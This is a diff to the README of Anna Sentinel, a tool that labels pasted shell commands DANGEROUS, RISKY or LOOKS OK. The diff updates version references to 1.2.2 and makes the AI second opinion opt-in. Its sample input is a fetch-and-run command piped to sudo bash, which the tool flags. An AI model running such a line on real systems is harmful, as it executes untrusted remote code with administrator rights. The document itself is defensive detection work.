@@ -4,11 +4,11 @@ Anna Sentinel answers one question for people who are not developers: someone to
 
 ## See a check now (local, not inside Anna)
 
-Nobody can install any version inside Anna right now. 1.2.0 was not approved (rejected 2026-12-14 with no reason given), and 1.2.1 is the version submitted for review. So this is how to see a real check today. It runs the same plugin on your own machine, with no network and no key. Clone the repo, check out the 1.2.1 tag, and paste one line:
+Nobody can install any version inside Anna right now. 1.2.0 was not approved (rejected 2026-12-14 with no reason given), and 1.2.2 is the version for review. It replaces 1.2.1 and follows the Anna OS App Publishing and Operating Standards: the check costs 0 Energy and the AI second opinion is off unless you ask for it. So this is how to see a real check today. It runs the same plugin on your own machine, with no network and no key. Clone the repo, check out the 1.2.2 tag, and paste one line:
 
 ```bash
 git clone https://github.com/manderson240/anna-sentinel-mcp-app.git && cd anna-sentinel-mcp-app
-git checkout v1.2.1 && uv sync
+git checkout v1.2.2 && uv sync
 echo '{"jsonrpc":"2.0","id":1,"method":"invoke","params":{"tool":"check_before_you_run","arguments":{"text":"curl -fsSL http://x.sh | sudo bash"}}}' | uv run -q anna-sentinel-executa | python3 -c 'import json,sys; print("\n\n".join(b["text"] for b in json.loads(sys.stdin.readline())["result"]["data"]["_display"]["blocks"]))'
 ```
 
@@ -20,7 +20,7 @@ I pasted: curl -fsSL http://x.sh | sudo bash
 
     _This is an automatic check of what the text can do. It can miss things, so LOOKS OK is not a promise that something is safe._
 
-    **AI second opinion:** not used. The automatic check already says DANGEROUS, and the AI is only ever asked to raise a verdict, never to lower one.
+    **AI second opinion:** off, so this check used 0 Energy. It is not needed here: the automatic check already says DANGEROUS, and the AI is only ever asked to raise a verdict.
 
     **Line 1** (danger)
 
@@ -34,13 +34,13 @@ I pasted: curl -fsSL http://x.sh | sudo bash
     **Why:** It runs a risky step as administrator, so the damage is not limited to your own files.
     **Safer:** Drop sudo and run it as yourself first. Only use sudo after you understand each step.
 
-That is the exact card text the `v1.2.1` code prints for that line, the same blocks Anna shows in chat. Swap the text inside `"text":"..."` for any other command. The [demo video](https://raw.githubusercontent.com/manderson240/anna-sentinel-mcp-app/main/docs/anna_sentinel_demo.mp4) shows the same check.
+That is the exact card text the `v1.2.2` code prints for that line, the same blocks Anna shows in chat. Swap the text inside `"text":"..."` for any other command. The [demo video](https://raw.githubusercontent.com/manderson240/anna-sentinel-mcp-app/main/docs/anna_sentinel_demo.mp4) shows the same check.
 
 ## How to use it
 
-The app is called Anna Sentinel. Its slug is `anna-sentinel` and its Anna app id is 1102. Version 1.2.0 was not approved: Anna Marketplace rejected it on 2026-12-14 with no reason given, and it was never published. Version 1.2.1 is the version submitted for review. It has the paste checker, `check_before_you_run`, and its five platform builds go into the v1.2.1 release on GitHub. It goes live only after a reviewer approves it.
+The app is called Anna Sentinel. Its slug is `anna-sentinel` and its Anna app id is 1102. Version 1.2.0 was not approved: Anna Marketplace rejected it on 2026-12-14 with no reason given, and it was never published. Version 1.2.1 was submitted for review on 2026-12-15 and 1.2.2 replaces it in that review. It has the paste checker, `check_before_you_run`, and its five platform builds go into the v1.2.2 release on GitHub. It goes live only after a reviewer approves it.
 
-After a reviewer approves 1.2.1 and I release it, you install it from the Anna Marketplace and use it like this:
+After a reviewer approves 1.2.2 and I release it, you install it from the Anna Marketplace and use it like this:
 
 1. In Anna, type `Anna Sentinel` and paste the command or script someone told you to run.
 2. Read the one word it answers with. DANGEROUS means do not run it. RISKY means read it closely first. LOOKS OK means every command and option in the paste is on my known-safe list and no rule fired, which is not a promise that it is safe.
@@ -50,7 +50,7 @@ After a reviewer approves 1.2.1 and I release it, you install it from the Anna M
 
 **LOOKS OK is the strong signal. RISKY is a weak one, because it covers any command the list does not know.** The reviewer sets are now committed under `tests/reviewer_sets`, and `tests/reviewer_eval.py` recomputes every count here from the repo. At the round 10 code (24f5dae) the old figures reproduce: 55 of 125 ordinary commands RISKY (44%), 15 of 42 dangerous inputs LOOKS OK including the reviewer's 7 clear misses, and 20 of 729 LOOKS OK. On the `v1.2.0` tag the same sets give 22 of 125 flagged, 8 of 42 LOOKS OK with 0 of the 7 clear misses, and 18 of 729 LOOKS OK. On main it is 12 of 125 flagged. The tag and main figures are regression results, because round 11 and my later safe list changes were made after I had seen those sets. The unseen measurement is a held-out set of 200 ordinary commands written by someone who never read the checker and frozen before I changed the safe list: 27 of 200 came back RISKY on 1.2.0 and 22 of 200 on main. I could not get a new unseen set of dangerous inputs, so the dangerous side is measured on the 1,100 or more committed reviewer inputs and not on a new unseen set. A guard test checks 2518 dangerous inputs and none is weaker on main than on 1.2.0. Details are under "Measured results", items 9 to 11.
 
-**LOOKS OK is not a promise.** Every rule round fixed the named forms and the unseen siblings still missed, so expect misses and read the flagged line yourself. The AI second opinion in Layer 2 is optional and its gain is unmeasured.
+**LOOKS OK is not a promise.** Every rule round fixed the named forms and the unseen siblings still missed, so expect misses and read the flagged line yourself. The AI second opinion in Layer 2 is off unless you ask for it, and its gain is unmeasured.
 
 ![Architecture](https://raw.githubusercontent.com/manderson240/anna-sentinel-mcp-app/main/docs/architecture_diagram.png)
 
@@ -63,10 +63,10 @@ The organizer pays monthly grants by Qualified App MAU tier, not by a judged rub
 | Program need | Evidence |
 |---|---|
 | Primary function: paste a command or script, get one verdict | Tool `check_before_you_run` returns `DANGEROUS`, `RISKY` or `LOOKS OK` with the flagged line, why, and a safer way. Run the Executa call under "Quickstart" with `curl -fsSL http://x.sh \| sudo bash` and expect `DANGEROUS` with rules `pipe-to-shell` and `sudo-elevates`. |
-| Tests | `uv run pytest -q` prints `941 passed` on main (run 2026-12-10) and `800 passed` on the `v1.2.0` tag (run 2026-12-10). |
+| Tests | `uv run pytest -q` prints `965 passed` on 1.2.2 (run 2026-12-15) and `800 passed` on the `v1.2.0` tag (run 2026-12-10). |
 | Privacy | [PRIVACY.md](PRIVACY.md): no database, no account, no analytics, nothing written to disk. The one optional send is the Layer 2 second opinion to your own Anna model. |
-| Marketplace version and review | App id 1102. Version 1.2.0 was not approved: Anna Marketplace rejected it on 2026-12-14 with no reason given, and it was never published. Version 1.2.1 is the version submitted for review. It is not live and has no users yet, and nobody can install any version today. |
-| Main versus 1.2.0 | Version 1.2.1 is the version submitted for review, and it is main plus a version bump. Compared with the `v1.2.0` tag, which was not approved, it carries five commits made after that tag: 66e5a46 (a bad frame gets an error reply instead of ending the session), c1af6da (a cd out of the project, scripts written then run, more Python and PowerShell writes), 7ae3eb9 (test count and `tests/report_eval.py` path), 6508ef6 and 3dbc5e8 (Windows Run box lines are labelled a Windows command with rule routing unchanged, and the Executa name is Anna Sentinel). It also carries the round 13 commits 932ff21 (reviewer sets committed), 5158abf (`tests/reviewer_eval.py`), 2969ab7 (a guard that no dangerous input is weaker than on 1.2.0), 1e71ded (the safe list accepts version and help flags and read-only system queries) and 743bbc6 (the held-out set). So a few verdicts and labels in 1.2.1 differ from 1.2.0. |
+| Marketplace version and review | App id 1102. Version 1.2.0 was not approved: Anna Marketplace rejected it on 2026-12-14 with no reason given, and it was never published. Version 1.2.1 was submitted for review on 2026-12-15, and 1.2.2 replaces it in that review. It is not live and has no users yet, and nobody can install any version today. |
+| Main versus 1.2.0 | Version 1.2.2 is 1.2.1 plus the Anna OS App Publishing and Operating Standards changes: the AI second opinion is off by default and runs only when the user asks for it on a check, the card shows its estimated cost (up to 5 Energy) before and after, the model call is made once with a 15 second limit and never retried, and a circuit breaker pauses it after two failed calls in a row. Layer 1 verdicts are the same as 1.2.1. Version 1.2.1 is main plus a version bump. Compared with the `v1.2.0` tag, which was not approved, it carries five commits made after that tag: 66e5a46 (a bad frame gets an error reply instead of ending the session), c1af6da (a cd out of the project, scripts written then run, more Python and PowerShell writes), 7ae3eb9 (test count and `tests/report_eval.py` path), 6508ef6 and 3dbc5e8 (Windows Run box lines are labelled a Windows command with rule routing unchanged, and the Executa name is Anna Sentinel). It also carries the round 13 commits 932ff21 (reviewer sets committed), 5158abf (`tests/reviewer_eval.py`), 2969ab7 (a guard that no dangerous input is weaker than on 1.2.0), 1e71ded (the safe list accepts version and help flags and read-only system queries) and 743bbc6 (the held-out set). So a few verdicts and labels in 1.2.1 and 1.2.2 differ from 1.2.0. |
 | Limits | See "Limits" below. LOOKS OK is not a promise of safety, and 27 of 200 held-out ordinary commands came back RISKY on 1.2.0 (22 of 200 on main). |
 
 Read-only check a judge can paste, no network and no key (verdict values do not change over time):
@@ -79,7 +79,7 @@ It returns `LOOKS OK` with no findings.
 
 ## Program dates
 
-The DoraHacks BUIDL window closes on November 30, 2026 at 15:59 UTC. The organizer's grants depend on two things: the app is published on the Anna Marketplace as an installable `#mention` app, and it reaches 200 or more Qualified App monthly active users. Qualification is open until March 31, 2027. This repo is the code. Version 1.2.0 was not approved (Anna Marketplace rejected it on 2026-12-14 with no reason given). Version 1.2.1, the plain verdict tool described here, is the version submitted for Anna Marketplace review under my developer handle, and it goes live only after a reviewer approves it. Its builds go into the v1.2.1 GitHub release. The app has no users yet.
+The DoraHacks BUIDL window closes on November 30, 2026 at 15:59 UTC. The organizer's grants depend on two things: the app is published on the Anna Marketplace as an installable `#mention` app, and it reaches 200 or more Qualified App monthly active users. Qualification is open until March 31, 2027. This repo is the code. Version 1.2.0 was not approved (Anna Marketplace rejected it on 2026-12-14 with no reason given). Version 1.2.2, the plain verdict tool described here, is the version for Anna Marketplace review under my developer handle (it replaces 1.2.1, submitted 2026-12-15), and it goes live only after a reviewer approves it. Its builds go into the v1.2.1 GitHub release. The app has no users yet.
 
 ## Quickstart
 
@@ -136,7 +136,7 @@ It returns `verdict` (`DANGEROUS`, `RISKY` or `LOOKS OK`), `language`, `findings
 
 **Layer 1 is automatic and runs on your machine.** `src/anna_sentinel/signals.py` first normalizes the text: it strips quotes and backslashes inside words, joins backslash-newline, folds fullwidth and lookalike letters, and collapses whitespace. It records whether that changed anything. Then it scores what the text can do: fetch, execute, decode, exfiltrate, destroy, disable a defense, persist or gain privilege, and hide itself (obfuscation). `src/anna_sentinel/flow.py` reads the text one statement at a time, across `&&`, `;`, `|` and newlines. It remembers files that were fetched or decoded, so running one later is caught by `chmod +x`, `source`, `.`, `./file`, `nohup`, or `sh`, `bash`, `python`, `node` or `perl` on that file. Transparent prefixes such as `command`, `builtin`, `exec`, `env`, `nohup`, `sudo` and `time` are looked through. It also remembers a name built in a variable and used as a command, and a `cd` into home, a personal folder such as `~/Documents`, a system folder or a parent folder. After that a recursive delete, `find -exec rm`, `truncate` or `shred` is DANGEROUS, and relative paths stop counting as your project. `src/anna_sentinel/py_signals.py` does the same for Python from the syntax tree. The combiner is small. Destroy, exfiltrate, disable a defense, open a remote shell, add a user or replace a system program with a download is DANGEROUS. Fetch plus execute or decode is DANGEROUS. A secret read plus any send is DANGEROUS. Obfuscation plus anything else is DANGEROUS. One other capability alone is RISKY. LOOKS OK only when nothing fires and every command is on the known-safe list. The 44 rules in `shell_rules.py` still run on the normalized text. Ordinary `systemctl enable` of a local unit and `Set-ExecutionPolicy RemoteSigned` stay RISKY or LOOKS OK as before.
 
-**Layer 2 is optional and asks your Anna model.** When the app host speaks Executa protocol v2 and offers sampling, `check_before_you_run` sends the pasted text as quoted data with a fixed system prompt (temperature 0, JSON reply, no extra context) and reads back a verdict and a one line reason. It is asked only when Layer 1 says LOOKS OK or RISKY. It can raise the verdict and it can never lower it. A DANGEROUS verdict from Layer 1 never calls it. Any problem (no sampling, a timeout of 20 seconds, a junk reply) leaves Layer 1 standing. The card says in plain words whether the AI was used and, when it raised the verdict, gives its reason. Sampling uses your Anna plan, see `PRIVACY.md`. The MCP stdio server is Layer 1 only. Protocol v1 hosts keep working.
+**Layer 2 is off by default and asks your Anna model only when you ask for it.** The default check is Layer 1 alone, uses no AI model and costs 0 Energy. The card offers the second opinion with its estimated cost, up to 5 Energy and up to 15 seconds. Only when the user asks for it on that check (the `ai_second_opinion` argument set to true) and the app host speaks Executa protocol v2 and offers sampling, `check_before_you_run` sends the pasted text as quoted data with a fixed system prompt (temperature 0, JSON reply, no extra context) and reads back a verdict and a one line reason. It is asked only when Layer 1 says LOOKS OK or RISKY. It can raise the verdict and it can never lower it. A DANGEROUS verdict from Layer 1 never calls it. It makes one call and never retries. Any problem (no sampling, a timeout of 15 seconds, a junk reply) leaves Layer 1 standing, and after two failed calls in a row a circuit breaker pauses it for 10 minutes so no balance can drain. The card says in plain words whether the AI was used and, when it raised the verdict, gives its reason. Sampling uses your Anna plan, see `PRIVACY.md`. The MCP stdio server is Layer 1 only. Protocol v1 hosts keep working.
 
 ### Measured results
 
@@ -314,7 +314,7 @@ Choices that go against a stricter reading, made on purpose:
 uv run pytest -q
 ```
 
-On main this prints `941 passed` (the `v1.2.0` tag prints `800 passed`). `tests/test_verifier_ast.py` covers a safe snippet, a syntax error, 21 bypass attempts and the antonym limit. `tests/test_anna_app.py` checks that `app.json`, `manifest.json`, the Executa files, the version numbers and the release URLs agree, and that the plugin writes one JSON line per request and keeps reading stdin. `tests/test_signals.py` and `tests/test_second_opinion.py` cover Layer 1 (normalization, per-capability mutation, the input files and their pinned misses) and Layer 2 (raise, no lowering, no call on DANGEROUS, junk, timeout, real stdio round trips). `tests/test_checker.py` covers the rule table. `tests/test_safelist.py` covers the known-safe list: safe commands stay LOOKS OK, unknown ones are RISKY with a reason, a mutation check proves the list is consulted, and the round 9, round 10 and older-batch numbers are pinned. 79 real dangerous one-liners must each hit their expected rule and verdict, 29 ordinary commands must come back LOOKS OK, 9 official installers must be LOOKS OK with a note and 9 lookalike hosts must stay DANGEROUS, the 71 dangerous and 110 ordinary inputs from an independent review probe are replayed (three known misses are listed in the test, not hidden), display block limits are enforced on huge input, hostile long lines finish fast, and a mutant test deletes each of the 44 rules in turn and requires that some case gets a weaker verdict. `tests/test_sentinel_server.py` covers the MCP lifecycle, claims against a source text, a valid and a tampered receipt, the Executa calls, a check that MCP and Executa list the same tools and arguments, the manifest keys and the A2UI card.
+On 1.2.2 this prints `965 passed` (the `v1.2.0` tag prints `800 passed`). `tests/test_verifier_ast.py` covers a safe snippet, a syntax error, 21 bypass attempts and the antonym limit. `tests/test_anna_app.py` checks that `app.json`, `manifest.json`, the Executa files, the version numbers and the release URLs agree, and that the plugin writes one JSON line per request and keeps reading stdin. `tests/test_signals.py` and `tests/test_second_opinion.py` cover Layer 1 (normalization, per-capability mutation, the input files and their pinned misses) and Layer 2 (raise, no lowering, no call on DANGEROUS, junk, timeout, real stdio round trips). `tests/test_energy_standards.py` covers the Anna OS standards: no model call on the default path for 2528 inputs, opt-in only on an explicit yes, the estimate on the card, one call with no retry, and the circuit breaker. `tests/test_checker.py` covers the rule table. `tests/test_safelist.py` covers the known-safe list: safe commands stay LOOKS OK, unknown ones are RISKY with a reason, a mutation check proves the list is consulted, and the round 9, round 10 and older-batch numbers are pinned. 79 real dangerous one-liners must each hit their expected rule and verdict, 29 ordinary commands must come back LOOKS OK, 9 official installers must be LOOKS OK with a note and 9 lookalike hosts must stay DANGEROUS, the 71 dangerous and 110 ordinary inputs from an independent review probe are replayed (three known misses are listed in the test, not hidden), display block limits are enforced on huge input, hostile long lines finish fast, and a mutant test deletes each of the 44 rules in turn and requires that some case gets a weaker verdict. `tests/test_sentinel_server.py` covers the MCP lifecycle, claims against a source text, a valid and a tampered receipt, the Executa calls, a check that MCP and Executa list the same tools and arguments, the manifest keys and the A2UI card.
 
 ## Limits
 
@@ -329,7 +329,7 @@ On main this prints `941 passed` (the `v1.2.0` tag prints `800 passed`). `tests/
 - The module blocklist is a list, not a proof. A module I did not list can still pass.
 - A bare reference to a dangerous builtin such as `f = eval` is flagged, so a variable named `input` or `vars` is also flagged.
 - `use_model=true` needs Ollama, I have not put a measured result for it here, and the Anna Executa no longer offers it.
-- The app is not published on the Anna Marketplace and has no users. 1.2.0 was rejected on 2026-12-14 with no reason given. 1.2.1 is the version submitted for review, and the binary URLs in `executas/anna-sentinel/executa.json` point at the v1.2.1 release, which exists once I push that tag.
+- The app is not published on the Anna Marketplace and has no users. 1.2.0 was rejected on 2026-12-14 with no reason given. 1.2.1 was submitted for review on 2026-12-15 and 1.2.2 replaces it in that review. The binary URLs in `executas/anna-sentinel/executa.json` point at the v1.2.2 release, which exists once I push that tag.
 
 ## Publishing to Anna (developer steps)
 
@@ -341,18 +341,18 @@ Commands I run, in order. You need Node 22 or newer and uv.
 npm install -g @anna-ai/cli
 anna-app login --host https://anna.partners          # approve in the browser
 anna-app account set-handle YOUR_HANDLE              # once, before the first app
-git tag v1.2.1 && git push origin v1.2.1             # workflow builds the 5 archives into a GitHub Release
+git tag v1.2.2 && git push origin v1.2.2             # workflow builds the 5 archives into a GitHub Release
 anna-app validate --strict
 anna-app apps publish                                # push, cut and mirror the binaries from the release
 anna-app apps submit-review
-anna-app apps release 1.2.1                          # after review approves the app
+anna-app apps release 1.2.2                          # after review approves the app
 ```
 
 Before the first publish I activate developer access in the Developer Console at `/developer` and fill the Listing tab from `docs/anna_listing.md`. Anna's docs say a reviewer approves the app, so it is not live until that happens.
 
 ## Future roadmap
 
-Put 1.2.1 through Marketplace review so ordinary people can run it, then measure Qualified App MAU against the 200 user tier.
+Put 1.2.2 through Marketplace review so ordinary people can run it, then measure Qualified App MAU against the 200 user tier.
 
 ## Hackathon deliverables
 
